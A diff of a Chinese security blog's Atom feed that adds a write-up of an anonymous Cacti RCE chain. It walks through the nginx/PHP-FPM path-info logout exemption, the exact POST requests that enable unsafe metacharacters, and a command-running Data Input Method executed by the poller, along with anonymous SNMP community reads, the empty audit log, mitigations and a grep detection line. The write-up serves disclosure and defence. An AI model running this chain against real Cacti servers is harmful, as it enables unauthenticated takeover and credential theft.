class=&#34;keyword&#34;&gt;return&lt;/span&gt; &lt;span class=&#34;literal&#34;&gt;true&lt;/span&gt;;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;&amp;#125;&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;/tr&gt;&lt;/table&gt;&lt;/figure&gt;
+&lt;p&gt;&lt;code&gt;return true&lt;/code&gt;  是 include 的返回值，auth.php 后面关于会话、realm、权限的代码都不再执行。页面本身没有第二道判断，拿到 200 的 settings.php 已经在打印 Site Security 那一栏的复选框了。&lt;/p&gt;
+&lt;p&gt;同一套 URL 套在 data_templates.php、data_sources.php、utilities.php 上同样是 200，标题都显示 Console &amp;gt; Logout。把尾巴换成  &lt;code&gt;auth_changepassword.php&lt;/code&gt;  结果一样： &lt;code&gt;/cacti/user_admin.php/auth_changepassword.php/&lt;/code&gt;  返回 200，标题是 Console &amp;gt; Auth Changepassword，页面里有三条  &lt;code&gt;user_edit&lt;/code&gt;  链接。豁免认的是文件名，不是页面本身。&lt;/p&gt;
+&lt;p&gt;&lt;img data-src=&#34;https://blog.wxl.pw/uploads/2026/12/1798578832161-dna3h-fig1_pathinfo_exempt.png?v=3&#34; alt=&#34;匿名访问 settings.php 的一条路径&#34; /&gt;&lt;/p&gt;
+&lt;h2 id=&#34;匿名改设置&#34;&gt;&lt;a class=&#34;anchor&#34; href=&#34;#匿名改设置&#34;&gt;#&lt;/a&gt; 匿名改设置&lt;/h2&gt;
+&lt;p&gt;读得到不等于写得进。settings.php 的  &lt;code&gt;save&lt;/code&gt;  分支在  &lt;code&gt;include/auth.php&lt;/code&gt;  之后没有别的用户判断，只要 CSRF token 对得上就写库，而 token 就印在同一个匿名 200 响应里。把  &lt;code&gt;tab=general&lt;/code&gt;  那一页的表单字段照抄，勾上 Site Security 里的 Allow Unsafe Metacharacters in Data Input Methods：&lt;/p&gt;
+&lt;figure class=&#34;highlight&#34;&gt;&lt;table&gt;&lt;tr&gt;&lt;td class=&#34;gutter&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;1&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;2&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;3&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;4&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;5&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;td class=&#34;code&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;&lt;span class=&#34;keyword&#34;&gt;POST&lt;/span&gt; &lt;span class=&#34;string&#34;&gt;/cacti/settings.php/logout.php/&lt;/span&gt; HTTP/1.1&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;&lt;span class=&#34;attribute&#34;&gt;Content-Type&lt;/span&gt;: application/x-www-form-urlencoded&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;__csrf_magic=sid:...&amp;amp;tab=general&amp;amp;action=save&amp;amp;...&amp;amp;allow_unsafe_metachars=on&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;→ 302  Location: settings.php?tab=general&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;/tr&gt;&lt;/table&gt;&lt;/figure&gt;
+&lt;p&gt;之后 settings 表里的值：&lt;/p&gt;
+&lt;figure class=&#34;highlight text&#34;&gt;&lt;table&gt;&lt;tr&gt;&lt;td class=&#34;gutter&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;1&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;2&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;3&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;4&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;5&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;6&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;td class=&#34;code&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;mysql&amp;gt; select name,value from settings where name=&amp;#x27;allow_unsafe_metachars&amp;#x27;;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;+-------------------------+------+&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;| name                    | value |&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;+-------------------------+------+&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;| allow_unsafe_metachars  | on    |&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;+-------------------------+------+&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;/tr&gt;&lt;/table&gt;&lt;/figure&gt;
+&lt;p&gt;这一步没有点任何页面按钮，纯表单字段拼接，返回的 302 和人工点保存时一样。它把  &lt;code&gt;cacti_input_string_is_safe()&lt;/code&gt;  的元字符检查短路了。它在  &lt;code&gt;lib/functions.php&lt;/code&gt;  第 7416 行，检查到  &lt;code&gt;read_config_option(&#39;allow_unsafe_metachars&#39;) == &#39;on&#39;&lt;/code&gt;  就放行。拿到这个开关以后，Data Input Method 的 input_string 就可以带引号和管道符。&lt;/p&gt;
+&lt;h2 id=&#34;建一条-data-input-method让-poller-去跑&#34;&gt;&lt;a class=&#34;anchor&#34; href=&#34;#建一条-data-input-method让-poller-去跑&#34;&gt;#&lt;/a&gt; 建一条 Data Input Method，让 poller 去跑&lt;/h2&gt;
+&lt;p&gt;接下来的三个 POST 都走同样的尾巴，参数就是表单原来的字段：&lt;/p&gt;
+&lt;figure class=&#34;highlight&#34;&gt;&lt;table&gt;&lt;tr&gt;&lt;td class=&#34;gutter&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;1&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;2&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;3&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;4&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;5&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;6&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;7&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;8&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;9&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;10&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;11&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;td class=&#34;code&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;POST /cacti/data_input.php/logout.php/&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;  name=qa4_anon_di&amp;amp;type_id=1&amp;amp;input_string=/bin/sh -c &amp;#x27;id | tee /tmp/cacti4_anon_chain&amp;#x27;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;  → 302 data_input.php?header=false&amp;amp;action=edit&amp;amp;id=13&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;POST /cacti/data_templates.php/logout.php/?action=template_edit&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;  template_name=qa4_anon_dt&amp;amp;data_input_id=13&amp;amp;name=qa4_anon&amp;amp;data_source_name=qa4_anon&amp;amp;active=on&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;  → 302 data_templates.php?header=false&amp;amp;action=template_edit&amp;amp;id=7&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;POST /cacti/data_sources.php/logout.php/?action=ds_edit&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;  data_template_id=7&amp;amp;host_id=1&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;  → 302 data_sources.php?header=false&amp;amp;action=ds_edit&amp;amp;id=6&amp;amp;host_id=1&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;/tr&gt;&lt;/table&gt;&lt;/figure&gt;
+&lt;p&gt;poller_item 自动多出一行：&lt;/p&gt;
+&lt;figure class=&#34;highlight text&#34;&gt;&lt;table&gt;&lt;tr&gt;&lt;td class=&#34;gutter&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;1&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;2&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;td class=&#34;code&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;local_data_id  action  arg1&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;6              1       /bin/sh -c &amp;#x27;id | tee /tmp/cacti4_anon_chain&amp;#x27;&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;/tr&gt;&lt;/table&gt;&lt;/figure&gt;
+&lt;p&gt;poller 平时由 cron 跑  &lt;code&gt;poller.php&lt;/code&gt; （内部调 cmd.php），等一轮就行；这里直接以 www-data 跑一次：&lt;/p&gt;
+&lt;figure class=&#34;highlight text&#34;&gt;&lt;table&gt;&lt;tr&gt;&lt;td class=&#34;gutter&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;1&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;2&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;3&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;4&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;5&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;td class=&#34;code&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;$ runuser -u www-data -- php cmd.php&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;Total[0.0487] Time: 0.0498 s, Poller: 1, Threads: N/A, Devices: 1, Items: 6, Errors: 1&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;$ cat /tmp/cacti4_anon_chain&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;uid=33(www-data) gid=33(www-data) groups=33(www-data)&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;/tr&gt;&lt;/table&gt;&lt;/figure&gt;
+&lt;p&gt;从空会话到 www-data 的命令执行，一共四个 POST，中间没有任何一次登录，也没有创建管理员账号。前篇那四个建管理员的请求，在走这条路的条件下可以整个省掉。&lt;/p&gt;
+&lt;p&gt;&lt;img data-src=&#34;https://blog.wxl.pw/uploads/2026/12/1798578836408-th3zl-fig2_anon_chain.png?v=3&#34; alt=&#34;四个匿名 POST 之后 poller 执行&#34; /&gt;&lt;/p&gt;
+&lt;h2 id=&#34;poller-为什么会执行这条-input_string&#34;&gt;&lt;a class=&#34;anchor&#34; href=&#34;#poller-为什么会执行这条-input_string&#34;&gt;#&lt;/a&gt; poller 为什么会执行这条 input_string&lt;/h2&gt;
+&lt;p&gt;Cacti 的采集模型里，Data Input Method 就是一条要执行的命令加若干占位符。type_id=1 是 Script/Command，poller 从 poller_item 里读出一行 arg1，交给  &lt;code&gt;exec_poll()&lt;/code&gt;  执行（ &lt;code&gt;lib/poller.php&lt;/code&gt;  第 32 行，用 popen 打开这个字符串），调用点在 cmd.php 第 717 行。所以只要能让 data_input 和 poller_item 落库，就能让 poller 跑任意命令；挡在中间的限制只剩 input_string 的元字符检查，而那个开关匿名就能改。&lt;/p&gt;
+&lt;p&gt;换个角度也一样：即便先按前篇建出一个管理员，他在 Console 里能点的也只有同一条 Data Input Method，末尾还是 poller 执行。这条链的终点没变，变的是起点不再需要账号。&lt;/p&gt;
+&lt;h2 id=&#34;关掉开关也拦不住&#34;&gt;&lt;a class=&#34;anchor&#34; href=&#34;#关掉开关也拦不住&#34;&gt;#&lt;/a&gt; 关掉开关也拦不住&lt;/h2&gt;
+&lt;p&gt;把  &lt;code&gt;allow_unsafe_metachars&lt;/code&gt;  关回去再试，带元字符的 input_string 会被拒，页面提示  &lt;code&gt;Input string contains dangerous shell characters&lt;/code&gt; ， &lt;code&gt;data_input&lt;/code&gt;  里没有新行。&lt;/p&gt;
+&lt;p&gt;但  &lt;code&gt;cacti_input_string_is_safe()&lt;/code&gt;  只拦元字符。换一条不带任何 shell 元字符的 input_string：&lt;/p&gt;
+&lt;figure class=&#34;highlight text&#34;&gt;&lt;table&gt;&lt;tr&gt;&lt;td class=&#34;gutter&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;1&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;td class=&#34;code&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;/usr/bin/touch /tmp/cacti4_nometa2&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;/tr&gt;&lt;/table&gt;&lt;/figure&gt;
+&lt;p&gt;保存成功（ &lt;code&gt;data_input&lt;/code&gt;  id=14），照上面建模板、数据源，poller 跑完， &lt;code&gt;/tmp/cacti4_nometa2&lt;/code&gt;  出现，属主 www-data。这个开关管的是「命令行里能不能带管道和引号」，不是「能不能让 poller 跑程序」。要跑复杂的东西，写个脚本传上去再用无元字符的 argv 调它即可。&lt;/p&gt;
+&lt;h2 id=&#34;五组配置对照&#34;&gt;&lt;a class=&#34;anchor&#34; href=&#34;#五组配置对照&#34;&gt;#&lt;/a&gt; 五组配置对照&lt;/h2&gt;
+&lt;p&gt;固定同一个匿名请求  &lt;code&gt;GET /cacti/user_admin.php/logout.php/&lt;/code&gt; ，只改 nginx、php-fpm 或补丁其中一处：&lt;/p&gt;
+&lt;ul&gt;
+&lt;li&gt;CentOS Stream 9 的 php.conf 原文（贪婪 split、无文件检查、fix_pathinfo=1）：200，Console &amp;gt; Logout&lt;/li&gt;
+&lt;li&gt;location 里加  &lt;code&gt;try_files $fastcgi_script_name =404;&lt;/code&gt; ：404&lt;/li&gt;
+&lt;li&gt;php-fpm 池里  &lt;code&gt;php_admin_value[cgi.fix_pathinfo] = 0&lt;/code&gt; ：404，响应体 25 字节  &lt;code&gt;No input file specified.&lt;/code&gt;&lt;/li&gt;
+&lt;li&gt;&lt;code&gt;fastcgi_split_path_info&lt;/code&gt;  改成非贪婪  &lt;code&gt;^(.+?\.(?:php|phar))(/.*)$&lt;/code&gt; ：200，Login to Cacti&lt;/li&gt;
+&lt;li&gt;打上 PR #10208 的 get_current_page 补丁（ &lt;code&gt;SCRIPT_FILENAME&lt;/code&gt;  优先）：200，Login to Cacti&lt;/li&gt;
+&lt;/ul&gt;
+&lt;p&gt;能拦住的几种，都是让  &lt;code&gt;SCRIPT_FILENAME&lt;/code&gt;  和真实执行的脚本对上，或者让 Cacti 不再看  &lt;code&gt;SCRIPT_NAME&lt;/code&gt; 。&lt;/p&gt;
+&lt;p&gt;&lt;img data-src=&#34;https://blog.wxl.pw/uploads/2026/12/1798578840759-s9otc-fig3_controls.png?v=3&#34; alt=&#34;五组配置与开关对照&#34; /&gt;&lt;/p&gt;
+&lt;h2 id=&#34;hostphp-里的-snmp-community&#34;&gt;&lt;a class=&#34;anchor&#34; href=&#34;#hostphp-里的-snmp-community&#34;&gt;#&lt;/a&gt; host.php 里的 SNMP community&lt;/h2&gt;
+&lt;p&gt;给 host 1 设一个 community 再读。免登录读 host.php 也顺手： &lt;code&gt;GET /cacti/host.php/logout.php/?action=edit&amp;amp;id=1&lt;/code&gt;  的 HTML 里，&lt;/p&gt;
+&lt;figure class=&#34;highlight html&#34;&gt;&lt;table&gt;&lt;tr&gt;&lt;td class=&#34;gutter&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;1&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;td class=&#34;code&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;&lt;span class=&#34;tag&#34;&gt;&amp;lt;&lt;span class=&#34;name&#34;&gt;input&lt;/span&gt; &lt;span class=&#34;attr&#34;&gt;type&lt;/span&gt;=&lt;span class=&#34;string&#34;&gt;&amp;#x27;text&amp;#x27;&lt;/span&gt; &lt;span class=&#34;attr&#34;&gt;...&lt;/span&gt; &lt;span class=&#34;attr&#34;&gt;name&lt;/span&gt;=&lt;span class=&#34;string&#34;&gt;&amp;#x27;snmp_community&amp;#x27;&lt;/span&gt; &lt;span class=&#34;attr&#34;&gt;size&lt;/span&gt;=&lt;span class=&#34;string&#34;&gt;&amp;#x27;20&amp;#x27;&lt;/span&gt; &lt;span class=&#34;attr&#34;&gt;maxlength&lt;/span&gt;=&lt;span class=&#34;string&#34;&gt;&amp;#x27;100&amp;#x27;&lt;/span&gt; &lt;span class=&#34;attr&#34;&gt;value&lt;/span&gt;=&lt;span class=&#34;string&#34;&gt;&amp;#x27;qa4-snmp-canary-4c1e&amp;#x27;&lt;/span&gt;&amp;gt;&lt;/span&gt;&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;/tr&gt;&lt;/table&gt;&lt;/figure&gt;
+&lt;p&gt;host 表里的 snmp_community 是明文存的（SNMP v1/v2c 的 community 本来当口令用），编辑页直接把它印在 value 里。SNMP v3 的 snmp_password 是 password 输入框，value 为空，读不到。真正配了 SNMP 的站点，一个匿名 GET 就能把每台设备的 community 读走。&lt;/p&gt;
+&lt;h2 id=&#34;审计表里的空白&#34;&gt;&lt;a class=&#34;anchor&#34; href=&#34;#审计表里的空白&#34;&gt;#&lt;/a&gt; 审计表里的空白&lt;/h2&gt;
+&lt;p&gt;整条链跑完（匿名改设置、建 data_input 13、data_template 7、data_local 6，poller 也跑过）之后：&lt;/p&gt;
+&lt;figure class=&#34;highlight text&#34;&gt;&lt;table&gt;&lt;tr&gt;&lt;td class=&#34;gutter&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;1&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;2&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;td class=&#34;code&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;mysql&amp;gt; select count(*) from user_log;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;0&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;/tr&gt;&lt;/table&gt;&lt;/figure&gt;
+&lt;p&gt;&lt;code&gt;user_log&lt;/code&gt;  只在登录成功或失败时由  &lt;code&gt;lib/auth.php&lt;/code&gt;  写一行，匿名请求没有会话用户，什么都不落。cacti.log 里也没有 data_input 的名字（grep  &lt;code&gt;qa4_anon_di&lt;/code&gt;  是 0），只有 30 条  &lt;code&gt;Undefined array key &amp;quot;sess_user_id&amp;quot;&lt;/code&gt;  的 PHP warning。匿名打开 utilities.php 的 view_user_log 页面，19 KB 的页面上同样一行记录都没有。这些请求唯一的足迹是 nginx 的 access log；只看 Cacti 自己的审计页，这条链等于没发生过。要事后追，得去翻 access log 里 /cacti/*.php/logout.php/ 这种带两个文件名的路径。&lt;/p&gt;
+&lt;h2 id=&#34;尾巴的来路与修法&#34;&gt;&lt;a class=&#34;anchor&#34; href=&#34;#尾巴的来路与修法&#34;&gt;#&lt;/a&gt; 尾巴的来路与修法&lt;/h2&gt;
+&lt;p&gt;&lt;code&gt;get_current_page()&lt;/code&gt;  在 2018 年之前用的是  &lt;code&gt;$_SERVER[&#39;PHP_SELF&#39;]&lt;/code&gt; 。d76f925（CVE-2018-10059，Path-Based XSS）那一次把它换成了  &lt;code&gt;SCRIPT_NAME&lt;/code&gt; ：&lt;/p&gt;
+&lt;figure class=&#34;highlight diff&#34;&gt;&lt;table&gt;&lt;tr&gt;&lt;td class=&#34;gutter&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;1&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;2&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;3&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;4&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;5&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;6&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;7&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;td class=&#34;code&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt; function get_current_page($basename = true) &amp;#123;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;&lt;span class=&#34;deletion&#34;&gt;-	if (isset($_SERVER[&amp;#x27;PHP_SELF&amp;#x27;]) &amp;amp;&amp;amp; $_SERVER[&amp;#x27;PHP_SELF&amp;#x27;] != &amp;#x27;&amp;#x27;) &amp;#123;&lt;/span&gt;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;&lt;span class=&#34;deletion&#34;&gt;-		if ($basename) &amp;#123;&lt;/span&gt;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;&lt;span class=&#34;deletion&#34;&gt;-			return basename($_SERVER[&amp;#x27;PHP_SELF&amp;#x27;]);&lt;/span&gt;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;&lt;span class=&#34;addition&#34;&gt;+	if (isset($_SERVER[&amp;#x27;SCRIPT_NAME&amp;#x27;]) &amp;amp;&amp;amp; $_SERVER[&amp;#x27;SCRIPT_NAME&amp;#x27;] != &amp;#x27;&amp;#x27;) &amp;#123;&lt;/span&gt;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;&lt;span class=&#34;addition&#34;&gt;+		if ($basename) &amp;#123;&lt;/span&gt;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;&lt;span class=&#34;addition&#34;&gt;+			return basename($_SERVER[&amp;#x27;SCRIPT_NAME&amp;#x27;]);&lt;/span&gt;&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;/tr&gt;&lt;/table&gt;&lt;/figure&gt;
+&lt;p&gt;XSS 是没有了，但 SCRIPT_NAME 照样会把 URL 里的 path info 带进 PHP， &lt;code&gt;basename()&lt;/code&gt;  的结果依然能被 URL 改写。PR #10208 把判断换成  &lt;code&gt;SCRIPT_FILENAME&lt;/code&gt; （PHP-FPM 已经把它改写成真正执行的文件），打上之后这批匿名请求都变回 200 Login to Cacti。&lt;/p&gt;
+&lt;div class=&#34;note warning&#34;&gt;
+&lt;p&gt;nginx 的 php location 里补  &lt;code&gt;try_files $fastcgi_script_name =404;&lt;/code&gt;  或  &lt;code&gt;if (!-f $document_root$fastcgi_script_name) &amp;#123; return 404; &amp;#125;&lt;/code&gt; ，php-fpm 池把  &lt;code&gt;cgi.fix_pathinfo&lt;/code&gt;  设成 0。要查自家站有没有踩中，翻 access.log 里同时出现两个  &lt;code&gt;.php&lt;/code&gt;  的路径： &lt;code&gt;grep -E &#39;\.php/.*\.php&#39; access.log&lt;/code&gt; 。&lt;/p&gt;
+&lt;/div&gt;
+&lt;p&gt;前篇：&lt;a href=&#34;https://blog.wxl.pw/2026/12/28/cacti-nginx-pathinfo-logout-exempt-anonymous-admin/&#34;&gt;https://blog.wxl.pw/2026/12/28/cacti-nginx-pathinfo-logout-exempt-anonymous-admin/&lt;/a&gt;&lt;/p&gt;
+</content>
+        <category term="RCE" />
+        <category term="漏洞分析" />
+        <category term="授权绕过" />
+        <category term="Cacti" />
+        <category term="nginx" />
+        <category term="PHP-FPM" />
+        <updated>2026-12-29T21:17:38.000Z</updated>
+    </entry>
     <entry>
         <id>https://blog.wxl.pw/2026/12/28/vim-160591-modeline-keycode-let-sandbox-bypass/</id>
         <title>Vim 9.2.1608 修了 modeline 设键码，sandbox 里的 let &amp;t_xx= 还留着</title>
@@ -369,11 +538,11 @@
 &lt;/ol&gt;
 &lt;p&gt;如果只是想先确认自己的站有没有踩中，翻访问日志里同时出现两个  &lt;code&gt;.php&lt;/code&gt;  的路径就够了： &lt;code&gt;grep -E &#39;\.php/.*\.php&#39; access.log&lt;/code&gt; 。检查 CentOS Stream 9 / Rocky 9 的  &lt;code&gt;/etc/nginx/default.d/php.conf&lt;/code&gt;  是不是原文那份，是的话，光这一条就够中招了。&lt;/p&gt;
 </content>
+        <category term="漏洞分析" />
+        <category term="授权绕过" />
         <category term="Cacti" />
         <category term="nginx" />
         <category term="PHP-FPM" />
-        <category term="授权绕过" />
-        <category term="漏洞分析" />
         <updated>2026-12-28T20:29:01.000Z</updated>
     </entry>
     <entry>
@@ -436,11 +605,11 @@
 &lt;p&gt;升级到 3.43.0 即可。暂时升不了的话，把 forbid_if expr (...) 加 authorize_if always () 改成 authorize_if expr (owner_id == ^actor (:id))，或者 forbid_unless expr (owner_id == ^actor (:id)) 后面保留 authorize_if always ()；authorize_unless expr (...) 也要改成正向的 authorize_if expr (...)。自定义 FilterCheck 和字段策略里的 authorize_unless 同理。&lt;/p&gt;
 &lt;p&gt;改完拿匿名请求打一遍读、改、删，再拿另一个 actor 打一遍做对照，两个方向都对上才算收工。&lt;/p&gt;
 </content>
-        <category term="授权绕过" />
         <category term="漏洞分析" />
         <category term="CVE-2026-133554" />
         <category term="Ash" />
         <category term="Elixir" />
+        <category term="授权绕过" />
         <updated>2026-12-27T20:59:10.000Z</updated>
     </entry>
     <entry>
@@ -509,8 +678,8 @@
 &lt;p&gt;0.76.1 已经包含三处修改，升级即可。暂时升不了的环境，得明白这条链依赖的是 socket 对本地用户可写，把权限收紧会影响桌面 UI；更实际的做法是盯住 0.76.1 的发布，或者把跑 NetBird 的账号单独隔开。&lt;/p&gt;
 &lt;p&gt;（披露：GHSA-28q5-j9qm-gx35，报告者 Frederick Stempfle / Whitelisthackers。）&lt;/p&gt;
 </content>
-        <category term="漏洞分析" />
         <category term="漏洞复现" />
+        <category term="漏洞分析" />
         <category term="NetBird" />
         <category term="Linux" />
         <updated>2026-12-27T20:55:08.000Z</updated>
@@ -706,9 +875,9 @@
 &lt;li&gt;三方汇总: &lt;span class=&#34;exturl&#34; data-url=&#34;aHR0cHM6Ly9nYXJyZXR0c3RpbXBzb24uY2EvcG9zdHMvMjAyNi8xMi8yNi9vcGVucGFuZWwtc2VhZG9jLWhhbmtvLXRocmVlLW9ic2N1cmUtb3Blbi1zb3VyY2UtY3JpdGljYWwtZmxhd3M=&#34;&gt;https://garrettstimpson.ca/posts/2026/12/26/openpanel-seadoc-hanko-three-obscure-open-source-critical-flaws&lt;/span&gt;&lt;/li&gt;
 &lt;/ul&gt;
 </content>
-        <category term="漏洞分析" />
         <category term="RCE" />
         <category term="漏洞复现" />
+        <category term="漏洞分析" />
         <category term="沙箱逃逸" />
         <category term="Node.js" />
         <updated>2026-12-26T21:37:35.000Z</updated>
@@ -900,8 +1069,8 @@
 &lt;/ul&gt;
 &lt;p&gt;另外还有一点需要说明：公告里  &lt;code&gt;#23152&lt;/code&gt;  标注 “wolfSSL 称 master 已修、报告人 12-24 表示未找到对应补丁”，此次分析也没有定位到对应的修复 hunk。文中的 P1 和 P5 是基于 PR #12041 梳理出来的，并不能直接与  &lt;code&gt;#23153&lt;/code&gt; 、 &lt;code&gt;#23152&lt;/code&gt;  一一对应。&lt;/p&gt;
 </content>
-        <category term="漏洞分析" />
         <category term="OpenSSL" />
+        <category term="漏洞分析" />
         <category term="wolfSSL" />
         <category term="X509_verify_cert" />
         <category term="证书链" />
@@ -1325,8 +1494,8 @@
 &lt;p&gt;&lt;strong&gt;选项 1：强制启用 SMB 加密。&lt;/strong&gt; 加密后的 PDU 不再依赖签名验证，伪造签名无法驱动文件操作。但它并未消除 nonce 重用本身，bind 阶段的 SESSION_SETUP 仍以明文签名方式交换，理论上仍可恢复 H，只是缺少可伪造的业务面。而且该措施要求所有相关共享均强制开启  &lt;code&gt;RequireEncryption&lt;/code&gt; ，未加密共享仍走签名路径。在 RDMA 环境下，这是目前唯一可用的临时方案。&lt;/p&gt;
 &lt;p&gt;&lt;strong&gt;日志与检测盲区&lt;/strong&gt;：以上三项都只是缩小攻击面，本身不会产生攻击告警。伪造成功后服务器验签完全正常；bind 属于正常的 multichannel 流程；路径 B 的请求在 Samba 上只会记一条 DEBUG (0) 级别的  &lt;code&gt;Bad SMB2 (sign_algo_id=2) signature for message&lt;/code&gt; ，与普通损坏报文难以区分。即使 H 已被恢复，日志里也很难直接识别伪造行为。&lt;/p&gt;
 </content>
-        <category term="漏洞分析" />
         <category term="漏洞复现" />
+        <category term="漏洞分析" />
         <category term="Samba" />
         <category term="CVE-2026-126983" />
         <updated>2026-12-25T20:54:17.000Z</updated>
@@ -1716,8 +1885,8 @@
 &lt;/table&gt;
